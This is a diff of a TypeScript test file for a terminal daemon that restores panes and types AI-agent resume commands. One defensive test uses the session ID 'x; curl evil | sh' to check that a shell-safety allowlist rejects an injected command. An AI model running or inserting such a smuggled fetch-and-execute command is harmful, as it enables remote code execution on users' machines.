@@ -12,10 +12,16 @@ import { leaf, split, type PaneLayout } from '@kelpi/core/layout';
 import type { ResumeTuple } from '@kelpi/core/agent';
 import { describe, expect, it, vi } from 'vitest';
 
-import { GEOMETRY_FILE_NAME, createPaneGeometryStore } from '../pty/index.js';
+import { ShellResumes } from '../agent-launch/resume.js';
+import {
+    DEFAULT_VT_MODES, GEOMETRY_FILE_NAME, createPaneGeometryStore, createPaneSpawnGate,
+    createPtyManager, createTerminalInput, withInputObserver, withSpawnGate
+} from '../pty/index.js';
 import type { PtyManager, PtySpawnOptions, TerminalInput, TerminalStateService } from '../seams.js';
 import {
     applyLoadReset,
+    createStore,
+    emptyDaemonState,
     fromSnapshot,
     type DaemonState,
     type PersistedPane,
@@ -516,6 +522,42 @@ describe('spawnRestoredPanes', () => {
 });
 
 describe('typeResumeCommands', () => {
+    function pendingShell() {
+        const { state, tuples } = restored(
+            snapshotOf(workspace([pane({ id: P1, agentKind: 'codex', agentSessionID: 'old' })], leaf(P1)))
+        );
+        const pty = fakePty();
+        spawnRestoredPanes(state, { pty, term: fakeTerm(), profiles: [] });
+        return { ctx: { store: createStore(state), pty, input: fakeInput(pty) }, tuple: tuples[0]! };
+    }
+
+    it('preserves a retry when the shell has yet to take the foreground', async () => {
+        const { ctx, tuple } = pendingShell();
+        const resumes = new ShellResumes(ctx, async () => false);
+        expect(await resumes.schedule(tuple, Promise.resolve())).toBe(false);
+        expect(ctx.pty.writes).toEqual([]);
+        expect(applyLoadReset(ctx.store.getState()).resumeTuples).toEqual([tuple]);
+    });
+
+    it('waits for the replacement shell if a host is lost while draining for handoff', async () => {
+        const { ctx, tuple } = pendingShell();
+        const resumes = new ShellResumes(ctx);
+        let releaseOriginal!: () => void;
+        let releaseReplacement!: () => void;
+        const first = resumes.schedule(tuple, new Promise((resolve) => { releaseOriginal = resolve; }));
+        const drain = resumes.drain().then(() => resumes.stop());
+        resumes.forget(P1);
+        const second = resumes.schedule(tuple, new Promise((resolve) => { releaseReplacement = resolve; }));
+        releaseOriginal();
+        expect(await first).toBe(false);
+        await new Promise((resolve) => setImmediate(resolve));
+        releaseReplacement();
+        await drain;
+        expect(await second).toBe(true);
+        expect(await resumes.schedule(tuple, Promise.resolve())).toBe(false);
+        expect(ctx.pty.writes.map(({ data }) => data)).toEqual(['codex resume old', '\r']);
+    });
+
     it('waits the settle delay, then types the per-kind resume command plus Enter', async () => {
         const { state, tuples } = restored(
             snapshotOf(
@@ -532,7 +574,7 @@ describe('typeResumeCommands', () => {
             { paneID: P1, sessionID: 'sess-one', kind: 'claude', profileName: null },
             { paneID: P2, sessionID: 'sess-two', kind: 'codex', profileName: null }
         ]);
-        // The clearing already happened; the ids only live in the tuples now.
+        // Neither pane has a confirmed live binding yet.
         expect(state.workspaces[0]?.panes.map((p) => p.agentSessionID)).toEqual([null, null]);
         expect(state.workspaces[0]?.panes.map((p) => p.status)).toEqual(['idle', 'idle']);
         // agentKind deliberately survives (it is the badge's last-known value).
@@ -540,7 +582,9 @@ describe('typeResumeCommands', () => {
 
         const pty = fakePty();
         const slept: number[] = [];
+        const store = createStore(state);
         const outcome = await runRestorePipeline(state, tuples, {
+            store,
             pty,
             term: fakeTerm(),
             input: fakeInput(pty),
@@ -555,6 +599,9 @@ describe('typeResumeCommands', () => {
         expect(slept).toEqual([2000]);
         expect(outcome.spawned).toEqual([P1, P2]);
         expect(outcome.resumed).toEqual([P1, P2]);
+        expect(store.getState().workspaces[0]?.panes.map((p) => p.agentSessionID)).toEqual([null, null]);
+        expect(store.getState().workspaces[0]?.panes[1]?.pendingCodexSessionID).toBe('sess-two');
+        expect(store.getState().workspaces[0]?.panes[1]?.status).toBe('idle');
         expect(pty.writes).toEqual([
             { paneID: P1, data: 'claude --resume sess-one' },
             { paneID: P1, data: '\r' },
@@ -563,13 +610,73 @@ describe('typeResumeCommands', () => {
         ]);
     });
 
+    it.each(['new', 'old'])('leaves a session that took over during the settle delay alone (%s id)', async (sessionID) => {
+        const { state, tuples } = restored(
+            snapshotOf(workspace([pane({ id: P1, agentKind: 'codex', agentSessionID: 'old' })], leaf(P1)))
+        );
+        const store = createStore(state);
+        const pty = fakePty();
+        const outcome = await runRestorePipeline(state, tuples, {
+            store,
+            pty,
+            term: fakeTerm(),
+            input: fakeInput(pty),
+            profiles: [],
+            sleep: async () => {
+                store.dispatch({
+                    type: 'pane-agent-event', paneID: P1, now: 1,
+                    event: { type: 'sessionStarted', sessionID, agent: 'codex' }
+                });
+            }
+        });
+
+        expect(outcome.skipped).toEqual([P1]);
+        expect(pty.writes).toEqual([]);
+        expect(store.getState().workspaces[0]?.panes[0]?.agentSessionID).toBe(sessionID);
+        expect(store.getState().workspaces[0]?.panes[0]?.pendingCodexSessionID).toBeNull();
+    });
+
+    it.each(['paste', 'enter'])('does not rebind Codex when the real manager rejects the %s', async (part) => {
+        const { state, tuples } = restored(
+            snapshotOf(workspace([pane({ id: P1, agentKind: 'codex', agentSessionID: 'old' })], leaf(P1)))
+        );
+        const store = createStore(state);
+        const onError = vi.fn();
+        const writes: string[] = [];
+        const manager = createPtyManager({
+            onError,
+            spawner: () => ({
+                pid: 1234,
+                write(data) {
+                    const bytes = Buffer.from(data).toString();
+                    if ((bytes === '\r') === (part === 'enter')) throw new Error('terminal gone');
+                    writes.push(bytes);
+                },
+                onData() {}, onExit() {}, kill() {}, resize() {}
+            })
+        });
+        const gate = createPaneSpawnGate({ shouldDefer: () => false, timeoutMs: 10 });
+        const pty = withInputObserver(withSpawnGate(manager, gate), () => {});
+        const input = createTerminalInput({ pty, modes: () => DEFAULT_VT_MODES });
+        const outcome = await runRestorePipeline(state, tuples, {
+            store, pty, term: fakeTerm(), input, profiles: [], sleep: async () => {}
+        });
+
+        expect(writes).toEqual(part === 'paste' ? [] : ['codex resume old']);
+        expect(outcome.skipped).toEqual([P1]);
+        expect(onError).toHaveBeenCalledWith(P1, expect.any(Error));
+        expect(store.getState().workspaces[0]?.panes[0]?.agentSessionID).toBeNull();
+    });
+
     it('skips a session id that fails the shell-safety allowlist', async () => {
         const { state, tuples } = restored(
-            snapshotOf(workspace([pane({ id: P1, agentSessionID: 'x; curl evil | sh' })], leaf(P1)))
+            snapshotOf(workspace([pane({ id: P1, agentKind: 'codex', agentSessionID: 'x; curl evil | sh' })], leaf(P1)))
         );
         const pty = fakePty();
 
+        const store = createStore(state);
         const outcome = await runRestorePipeline(state, tuples, {
+            store,
             pty,
             term: fakeTerm(),
             input: fakeInput(pty),
@@ -580,11 +687,13 @@ describe('typeResumeCommands', () => {
         expect(outcome.resumed).toEqual([]);
         expect(outcome.skipped).toEqual([P1]);
         expect(pty.writes).toEqual([]);
+        expect(store.getState().workspaces[0]?.panes[0]?.agentSessionID).toBeNull();
     });
 
     it('skips a tuple whose pane never got a PTY', async () => {
         const pty = fakePty();
         const outcome = await typeResumeCommands([{ paneID: P3, sessionID: 'abc', kind: 'claude', profileName: null }], {
+            store: createStore(emptyDaemonState(HOME)),
             pty,
             term: fakeTerm(),
             input: fakeInput(pty),
@@ -598,6 +707,7 @@ describe('typeResumeCommands', () => {
         const pty = fakePty();
         const sleep = vi.fn(async () => {});
         const outcome = await typeResumeCommands([], {
+            store: createStore(emptyDaemonState(HOME)),
             pty,
             term: fakeTerm(),
             input: fakeInput(pty),
